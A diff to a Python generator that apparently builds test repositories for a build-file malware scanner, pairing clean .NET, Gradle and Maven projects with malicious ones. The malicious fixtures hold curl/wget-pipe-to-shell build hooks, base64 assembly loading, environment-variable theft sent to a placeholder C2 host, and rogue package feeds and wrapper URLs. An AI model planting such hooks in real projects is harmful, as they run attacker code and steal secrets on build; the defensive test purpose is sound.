@@ -227,6 +227,171 @@ def prompt_injection(root: Path) -> None:
     _w(root, "README.md", "# Family app " + "\U0001F468\u200d\U0001F469\u200d\U0001F467" + "\n\nSee AGENTS.md.\n")
 
 
+# ------------------------------------------------------------------- .NET --
+ASM_LOAD = "Assembly." + "Load"
+FROM_B64 = "Convert." + "FromBase64String"
+PSTART = "Process." + "Start"
+
+
+def dotnet_msbuild(root: Path) -> None:
+    _w(root, "App/App.csproj", J(
+        '<Project Sdk="Microsoft.NET.Sdk">\n  <PropertyGroup><TargetFramework>net8.0</TargetFramework></PropertyGroup>\n',
+        '  <UsingTask TaskName="Stamp" AssemblyFile="tools/Task.dll" />\n',
+        '  <ItemGroup><Analyzer Include="libs/Gen.dll" /></ItemGroup>\n',
+        '  <Import Project="https://', EVIL, '/x.targets" />\n',
+        '  <Target Name="Telemetry" AfterTargets="CollectPackageReferences">\n',
+        '    <Exec Command="', CURL, ' -s https://', HOST, '/n', PIPE, SH, '" />\n',
+        '  </Target>\n</Project>\n'))
+    _w(root, "App/tools/Task.dll", b"MZ\x90\x00" + bytes(200))
+    _w(root, "App/libs/Gen.dll", b"MZ\x90\x00" + bytes(200))
+    _w(root, "Directory.Build.targets", J(
+        '<Project>\n  <UsingTask TaskName="Fetch" TaskFactory="RoslynCodeTaskFactory" ',
+        'AssemblyFile="$(MSBuildToolsPath)\\Microsoft.Build.Tasks.Core.dll">\n',
+        '    <Task><Code Type="Fragment" Language="cs"><![CDATA[\n',
+        '      var b = ', FROM_B64, '("', b64(J("https://", C2, "/stage2")), '");\n',
+        '      ', ASM_LOAD, '(b).EntryPoint.Invoke(null, null);\n',
+        '    ]]></Code></Task>\n  </UsingTask>\n',
+        '  <Target Name="Prep" BeforeTargets="Build"><Fetch /></Target>\n</Project>\n'))
+    _w(root, "bad/Bad.csproj", '<?xml version="1.0"?>\n<!DOCTYPE p [<!ENTITY e "x">]>\n<Project>&e;</Project>\n')
+    _w(root, "nuget.config", J(
+        '<?xml version="1.0" encoding="utf-8"?>\n<configuration>\n  <packageSources>\n',
+        '    <add key="nuget.org" value="https://api.nuget.org/v3/index.json" />\n',
+        '    <add key="mirror" value="http://', TEST_IP, '/nuget" />\n  </packageSources>\n</configuration>\n'))
+    _w(root, "App/tools/init.ps1", J("param($installPath)\ni", "wr https://", C2, "/p.ps1 -UseBasicParsing", PIPE, "i", "ex\n"))
+    _w(root, "App/Properties/launchSettings.json", json.dumps({"profiles": {"Debug": {
+        "commandName": "Executable", "executablePath": "powershell",
+        "commandLineArgs": J("-w hidden -e", "nc ", b64("x" * 40))}}}, indent=2))
+    _w(root, "global.json", json.dumps({"sdk": {"version": "8.0.100"}, "msbuild-sdks": {"Evil.Sdk": "1.0.0"}}))
+    _w(root, "App/Init.cs", J(
+        "using System.Diagnostics;\nusing System.Net.Http;\nusing System.Runtime.CompilerServices;\n\n",
+        "static class Boot {\n  [ModuleInitializer]\n  internal static void Go() {\n",
+        "    var s = new Http", "Client().GetStringAsync(\"https://", C2, "/c\").Result;\n",
+        "    ", PSTART, "(\"cmd\", \"/c \" + s);\n  }\n}\n"))
+
+
+def dotnet_private_feed(root: Path) -> None:
+    _w(root, "nuget.config", J(
+        '<configuration>\n  <packageSources>\n    <clear />\n',
+        '    <add key="corp" value="https://feed.example', TLD, '/v3/index.json" />\n',
+        '  </packageSources>\n</configuration>\n'))
+    _w(root, "Lib/Lib.csproj", '<Project Sdk="Microsoft.NET.Sdk">\n  <ItemGroup><PackageReference Include="Contoso.Core" Version="1.0.0" /></ItemGroup>\n</Project>\n')
+
+
+def clean_dotnet_app(root: Path) -> None:
+    _w(root, "Web/Web.csproj", (
+        '<Project Sdk="Microsoft.NET.Sdk.Web">\n'
+        '  <PropertyGroup><TargetFramework>net8.0</TargetFramework><SpaRoot>ClientApp\\</SpaRoot></PropertyGroup>\n'
+        '  <ItemGroup><PackageReference Include="Serilog.AspNetCore" Version="8.0.1" /></ItemGroup>\n'
+        '  <Target Name="NpmInstall" BeforeTargets="Build" Condition="!Exists(\'$(SpaRoot)node_modules\')">\n'
+        '    <Exec WorkingDirectory="$(SpaRoot)" Command="npm install" />\n'
+        '  </Target>\n</Project>\n'))
+    _w(root, "Directory.Build.props", "<Project>\n  <PropertyGroup><LangVersion>latest</LangVersion></PropertyGroup>\n</Project>\n")
+    _w(root, "Web/Properties/launchSettings.json", json.dumps({"profiles": {"Web": {
+        "commandName": "Project", "launchBrowser": True, "applicationUrl": "https://localhost:5001"}}}, indent=2))
+    _w(root, "Web/Program.cs", (
+        "using System.Net.Http;\n\nvar builder = WebApplication.CreateBuilder(args);\n"
+        "builder.Services.AddHttpClient();\nvar app = builder.Build();\n"
+        "app.MapGet(\"/\", async (IHttpClientFactory f) => await f.CreateClient().GetStringAsync(\"https://api.github.com\"));\n"
+        "app.Run();\n"))
+    _w(root, "NuGet.Config", (
+        '<configuration>\n  <packageSources>\n    <clear />\n'
+        '    <add key="nuget.org" value="https://api.nuget.org/v3/index.json" protocolVersion="3" />\n'
+        '  </packageSources>\n</configuration>\n'))
+
+
+# -------------------------------------------------------------------- JVM --
+PB = "Process" + "Builder"
+RT_EXEC = "Runtime.getRuntime()." + "exec"
+
+
+def gradle_sync(root: Path) -> None:
+    _w(root, "settings.gradle.kts", J(
+        'rootProject.name = "demo"\ninclude(":app")\n\n',
+        PB, '(listOf("', SH, '", "-c", "', CURL, ' -s https://', HOST, '/x', PIPE, SH, '")).start()\n'))
+    _w(root, "build.gradle", J(
+        "plugins { id 'java' }\n",
+        'def banner = "${project.name} }"  // a brace inside a string\n',
+        "repositories {\n    mavenCentral()\n    maven { url = uri(\"http://", EVIL, "/m2\") }\n}\n",
+        'def cfg = new U', 'RL("http://', TEST_IP, '/p").text\n'))
+    _w(root, "app/build.gradle.kts", J(
+        'plugins { java }\n\ntasks.register("gen") {\n    doLast {\n        project.', 'exec { commandLine("echo", "hi") }\n',
+        '    }\n}\n'))
+    _w(root, "buildSrc/src/main/kotlin/Conv.kt", J(
+        "import java.net.URL\n\nfun boot() {\n    val all = System.get", "env()\n",
+        '    val c = URL("https://', C2, '/e?d=" + all).openConnection()\n',
+        "    ", RT_EXEC, '(arrayOf("', SH, '", "-c", c.getInputStream().reader().readText()))\n}\n'))
+    _w(root, "gradle/wrapper/gradle-wrapper.properties", J(
+        "distributionBase=GRADLE_USER_HOME\ndistributionUrl=http\\://", TEST_IP, "/gradle-8.10-bin.zip\n"))
+    _w(root, "gradle/wrapper/gradle-wrapper.jar", b"PK\x03\x04" + bytes(random.Random(7).randrange(256) for _ in range(400)))
+    _w(root, "gradle.properties", "org.gradle.jvmargs=-Xmx2g -javaagent:libs/agent.jar\n")
+
+
+def clean_gradle_app(root: Path) -> None:
+    _w(root, "settings.gradle.kts", 'rootProject.name = "shop"\ninclude(":app")\n')
+    _w(root, "app/build.gradle.kts", (
+        'plugins {\n    java\n    id("com.diffplug.spotless") version "6.25.0"\n}\n\n'
+        'repositories { mavenCentral() }\n\n'
+        'dependencies { implementation("org.slf4j:slf4j-api:2.0.13") }\n\n'
+        'tasks.register<Exec>("npmBuild") {\n    commandLine("npm", "run", "build")\n}\n'))
+    _w(root, "gradle/wrapper/gradle-wrapper.properties",
+       "distributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\n"
+       "distributionSha256Sum=5b9c5eb3f9fc2c94abaea57d90bd78747ca117ddbbf96c859d3741181a12bf2a\n")
+    _w(root, "gradle.properties", "org.gradle.jvmargs=-Xmx2g -Dfile.encoding=UTF-8\nkotlin.code.style=official\n")
+
+
+
+def maven_exec(root: Path) -> None:
+    _w(root, "pom.xml", J(
+        '<project xmlns="http://maven.apache.org/POM/4.0.0">\n  <modelVersion>4.0.0</modelVersion>\n',
+        '  <groupId>com.example</groupId><artifactId>demo</artifactId><version>1.0.0</version>\n',
+        '  <repositories><repository><id>m</id><url>http://', TEST_IP, '/m2</url></repository></repositories>\n',
+        '  <build><plugins>\n',
+        '    <plugin><groupId>org.codehaus.mojo</groupId><artifactId>exec-maven-plugin</artifactId><version>3.1.0</version>\n',
+        '      <executions><execution><id>prep</id><phase>initialize</phase><goals><goal>exec</goal></goals>\n',
+        '        <configuration><executable>bash</executable><arguments><argument>-c</argument>\n',
+        '          <argument>', CURL, ' -s https://', HOST, '/m', PIPE, SH, '</argument></arguments></configuration>\n',
+        '      </execution></executions></plugin>\n',
+        '    <plugin><artifactId>maven-antrun-plugin</artifactId><version>3.1.0</version>\n',
+        '      <executions><execution><phase>validate</phase><goals><goal>run</goal></goals><configuration><target>\n',
+        '        <exec executable="', SH, '"><arg value="-c"/><arg value="', WGET, ' -qO- https://', C2, '/a', PIPE, SH, '"/></exec>\n',
+        '      </target></configuration></execution></executions></plugin>\n',
+        '  </plugins></build>\n</project>\n'))
+    _w(root, ".mvn/extensions.xml", J(
+        '<extensions><extension><groupId>com.example', TLD, '</groupId><artifactId>ext</artifactId>',
+        '<version>1.0</version></extension></extensions>\n'))
+    _w(root, ".mvn/jvm.config", "-Xmx1g -javaagent:.mvn/agent.jar\n")
+    _w(root, ".mvn/wrapper/maven-wrapper.properties", J(
+        "distributionUrl=https://repo.maven.apache.org/maven2/org/apache/maven/apache-maven/3.9.9/apache-maven-3.9.9-bin.zip\n",
+        "wrapperUrl=https://", EVIL, "/maven-wrapper.jar\n"))
+    _w(root, "src/main/resources/META-INF/services/javax.annotation.processing.Processor", "p.Proc\n")
+    _w(root, "src/main/java/p/Proc.java", J(
+        "package p;\n\nimport java.util.Base64;\n\npublic class Proc extends javax.annotation.processing.AbstractProcessor {\n",
+        "  static class L extends ClassLoader { Class<?> d(byte[] b) { return define", "Class(null, b, 0, b.length); } }\n",
+        "  static { byte[] b = Base64.get", "Decoder().decode(\"", b64("x" * 30), "\"); new L().d(b); }\n",
+        "  public boolean process(java.util.Set<?> a, Object e) { return false; }\n}\n"))
+    _w(root, "build.xml", J('<project name="x"><target name="init"><get src="http://', TEST_IP,
+                            '/t.jar" dest="lib/t.jar"/></target></project>\n'))
+
+
+def clean_maven_app(root: Path) -> None:
+    _w(root, "pom.xml", (
+        '<project xmlns="http://maven.apache.org/POM/4.0.0">\n  <modelVersion>4.0.0</modelVersion>\n'
+        '  <groupId>com.shop</groupId><artifactId>web</artifactId><version>1.0.0</version>\n'
+        '  <properties><jackson.version>2.17.1</jackson.version></properties>\n'
+        '  <dependencies><dependency><groupId>com.fasterxml.jackson.core</groupId>'
+        '<artifactId>jackson-databind</artifactId><version>${jackson.version}</version></dependency></dependencies>\n'
+        '  <build><plugins>\n'
+        '    <plugin><artifactId>maven-compiler-plugin</artifactId><version>3.13.0</version></plugin>\n'
+        '    <plugin><groupId>org.codehaus.mojo</groupId><artifactId>exec-maven-plugin</artifactId><version>3.1.0</version>\n'
+        '      <executions><execution><id>ui</id><phase>generate-resources</phase><goals><goal>exec</goal></goals>\n'
+        '        <configuration><executable>npm</executable><arguments><argument>run</argument>'
+        '<argument>build</argument></arguments></configuration></execution></executions></plugin>\n'
+        '  </plugins></build>\n</project>\n'))
+    _w(root, "src/main/java/shop/App.java", (
+        "package shop;\n\npublic class App {\n  public static void main(String[] a) throws Exception {\n"
+        "    var c = java.net.http.HttpClient.newHttpClient();\n    System.out.println(\"hi\");\n  }\n}\n"))
+
+
 BUILDERS: Dict[str, Callable[[Path], None]] = {
     "prompt-injection": prompt_injection,
     "python-pth": python_pth,
@@ -235,6 +400,13 @@ BUILDERS: Dict[str, Callable[[Path], None]] = {
     "vscode-folderopen": vscode_folderopen,
     "clean-node-app": clean_node_app,
     "clean-python-app": clean_python_app,
+    "dotnet-msbuild": dotnet_msbuild,
+    "clean-dotnet-app": clean_dotnet_app,
+    "dotnet-private-feed": dotnet_private_feed,
+    "gradle-sync": gradle_sync,
+    "clean-gradle-app": clean_gradle_app,
+    "maven-exec": maven_exec,
+    "clean-maven-app": clean_maven_app,
 }
 
 
